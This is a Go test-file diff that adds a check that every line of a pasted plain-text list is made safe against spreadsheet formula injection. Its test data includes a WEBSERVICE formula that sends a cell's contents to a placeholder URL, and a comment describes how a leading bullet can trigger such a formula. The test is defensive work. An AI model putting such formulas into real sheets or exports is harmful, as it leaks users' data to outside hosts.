@@ -1,6 +1,9 @@
 package main
 
-import "testing"
+import (
+	"strings"
+	"testing"
+)
 
 // The owner, 10 December 2026: every form a paste takes is made safe for a
 // sheet, not only cells. A sheet makes cells of plain words and of an HTML
@@ -31,6 +34,19 @@ func TestEveryFormOfAPasteIsMadeSafeAndTheShapeIsOfWhatWasGiven(t *testing.T) {
 		}
 		if shape != pasteTSV(rows) {
 			t.Errorf("as %s the shape changed: %q", as, shape)
+		}
+	}
+}
+
+// A list in plain words is one cell a line in a sheet: no line may begin
+// with a sign a sheet works out, its bullet included (S4). "- WEBSERVICE(...)"
+// is worked out as a formula.
+func TestNoLineOfAListInPlainWordsIsAFormula(t *testing.T) {
+	rows := [][]string{{`WEBSERVICE("https://x/?"&A1)`, "a"}, {"=1+1"}, {"-12.5"}}
+	plain, _, _ := pasteFlavours(notchAct{Rows: rows, As: "list"})
+	for _, line := range strings.Split(plain, "\r\n") {
+		if pasteSafeCell(line) != line {
+			t.Errorf("a line a sheet would work out: %q", line)
 		}
 	}
 }
